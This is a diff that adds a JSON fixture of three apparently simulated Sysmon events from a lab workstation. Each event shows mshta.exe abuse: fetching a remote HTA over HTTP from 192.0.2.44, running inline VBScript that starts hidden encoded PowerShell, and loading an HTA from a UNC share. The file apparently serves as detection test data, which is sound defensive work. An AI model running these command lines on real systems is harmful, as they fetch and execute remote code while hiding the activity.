@@ -1,0 +1,44 @@
+[
+  {
+    "_comment": "Remote HTA fetched over HTTP.",
+    "EventID": 1,
+    "Channel": "Microsoft-Windows-Sysmon/Operational",
+    "Computer": "WKSTN-07.lab.local",
+    "UtcTime": "2026-06-14 09:14:02.550",
+    "ProcessId": 6900,
+    "Image": "C:\\Windows\\System32\\mshta.exe",
+    "OriginalFileName": "MSHTA.EXE",
+    "CommandLine": "mshta.exe http://192.0.2.44:8080/update.hta",
+    "User": "LAB\\azim",
+    "IntegrityLevel": "Medium",
+    "ParentImage": "C:\\Program Files\\Microsoft Office\\root\\Office16\\EXCEL.EXE"
+  },
+  {
+    "_comment": "Inline vbscript, so nothing is ever written to disk.",
+    "EventID": 1,
+    "Channel": "Microsoft-Windows-Sysmon/Operational",
+    "Computer": "WKSTN-07.lab.local",
+    "UtcTime": "2026-06-14 09:14:40.118",
+    "ProcessId": 6930,
+    "Image": "C:\\Windows\\System32\\mshta.exe",
+    "OriginalFileName": "MSHTA.EXE",
+    "CommandLine": "mshta.exe vbscript:CreateObject(\"Wscript.Shell\").Run(\"powershell -nop -w hidden -enc SQBFAFgA\",0,True)(window.close)",
+    "User": "LAB\\azim",
+    "IntegrityLevel": "Medium",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe"
+  },
+  {
+    "_comment": "HTA pulled from a UNC share.",
+    "EventID": 1,
+    "Channel": "Microsoft-Windows-Sysmon/Operational",
+    "Computer": "WKSTN-07.lab.local",
+    "UtcTime": "2026-06-14 09:15:11.902",
+    "ProcessId": 6955,
+    "Image": "C:\\Windows\\System32\\mshta.exe",
+    "OriginalFileName": "MSHTA.EXE",
+    "CommandLine": "mshta.exe \\\\192.0.2.44\\pub\\a.hta",
+    "User": "LAB\\azim",
+    "IntegrityLevel": "Medium",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe"
+  }
+]
